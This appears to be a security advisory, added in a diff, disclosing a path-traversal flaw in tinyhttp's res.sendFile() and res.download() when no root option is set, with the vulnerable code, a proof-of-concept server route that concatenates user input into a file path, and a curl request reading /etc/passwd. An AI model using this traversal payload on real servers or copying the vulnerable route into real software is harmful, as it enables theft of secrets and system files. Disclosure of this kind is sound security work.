@@ -1,0 +1,70 @@
+tinyhttp: Path Traversal in `res.sendFile()` and `res.download()` when `root` option is not specified.
+
+### Summary
+`res.sendFile()` and `res.download()` in `@tinyhttp/send` v2.2.5 fail to check for directory traversal sequences (`../`) when the `root` option is omitted. This allows an attacker to read **any file on the server filesystem** accessible to the Node.js process (including `/etc/passwd`).
+
+### Details
+Vulnerable part of the code:
+file: `@tinyhttp/send/dist/sendFile.js` (lines 30–37)
+```js
+const filePath = root
+    ? (() => {
+        const normalizedPath = normalize(`.${sep}${path}`);
+        if (UP_PATH_REGEXP.test(normalizedPath))
+            throw new TypeError('path must not contain ".."');
+        return join(root, normalizedPath);
+      })()
+    : path;   // ← NO CHECK when root is undefined
+```
+
+Security check with error `TypeError('path must not contain ".."');`  is only performed if root is specified. If it is not specified, path traversal is possible.
+
+#### Citation from documentation:
+```
+res.sendFile
+Sends a file by piping a stream to response. It also checks for extension to set a proper Content-Type header field.
+Path argument must be absolute. To use a relative path, specify the root option first.
+res.sendFile('song.mp3', { root: process.cwd() }, (err) => console.log(err))
+```
+
+#### Security Consideration
+
+Check for presence of ".." (path traversal) should be performed even for absolute paths as developers may implement file download with following pattern:
+```js
+app.get('/file', (req, res) => {
+    res.sendFile('/var/uploads/' + req.query.name);   // ← vulnerable
+});
+```
+
+### PoC
+```js
+import { App } from '@tinyhttp/app';
+import { createReadStream } from 'node:fs';
+import { resolve } from 'node:path';
+
+const app = new App();
+
+// ─── VULNERABLE: download()
+app.get('/vuln-download', (req, res) => {
+  const file = req.query.file || 'hello.txt';
+  try {
+    res.download("/tmp/uploads/"+file);
+  } catch (err) {
+    res.status(500).send(`Error: ${err.message}`);
+  }
+});
+
+app.listen(3000, () => console.log('PoC server on http://localhost:3000'));
+```
+
+#### Exploit:
+```bash
+curl 'http://localhost:3000/vuln-download?file=../../../etc/passwd'
+
+root:x:0:0:root:/root:/bin/sh
+bin:x:1:1:bin:/bin:/sbin/nologin
+daemon:x:2:2:daemon:/sbin:/sbin/nologin
+```
+
+### Impact
+An attacker can obtain any files that are readable by Node.js process (arbitrary file read: source code, configs, secrets, private keys, database files).
